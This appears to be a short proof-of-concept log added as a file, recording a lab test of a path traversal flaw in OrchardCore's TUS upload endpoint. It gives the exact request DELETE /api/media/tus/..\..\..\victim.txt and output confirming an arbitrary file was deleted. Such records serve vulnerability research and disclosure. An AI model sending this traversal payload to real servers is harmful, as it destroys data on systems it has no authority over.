@@ -1,0 +1,3 @@
+OrchardCore commit: 382bc1cb208abec441fda9c948ac6a4ca7c65c83 Tested on: Windows (net11.0), SQLite, AutoSetup TUS feature: OrchardCore.Media.Tus enabled Temp root: E:\vastaiQwen3.8-27b\hunts\oss-aspnet\lab\temp\Default\TusUploads Victim: E:\vastaiQwen3.8-27b\hunts\oss-aspnet\lab\victim.txt Result: DELETE /api/media/tus/..\..\..\victim.txt -> HTTP 204, victim deleted  [*] login status=302 location=/ -> OK
+[*] DELETE ..\..\..\victim.txt            -> 204 | victim exists: False
+[+] CONFIRMED: arbitrary file deleted via TUS uploadId traversal
